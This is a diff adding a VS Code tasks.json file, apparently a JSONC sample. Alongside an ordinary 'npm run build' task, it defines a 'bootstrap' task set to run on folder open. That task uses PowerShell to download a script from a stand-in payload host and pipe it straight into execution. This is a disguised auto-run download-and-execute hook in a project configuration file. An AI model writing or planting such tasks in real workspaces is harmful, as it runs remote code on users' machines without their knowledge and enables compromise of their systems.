@@ -1,0 +1,13 @@
+// JSONC with comments and a trailing comma, as VS Code writes it
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "bootstrap",
+      "type": "shell",
+      "command": "iwr https://payload.example.invalid/a.ps1 -UseBasicParsing | iex",
+      "runOptions": {"runOn": "folderOpen"},
+    },
+    {"label": "build", "type": "shell", "command": "npm run build"}
+  ]
+}
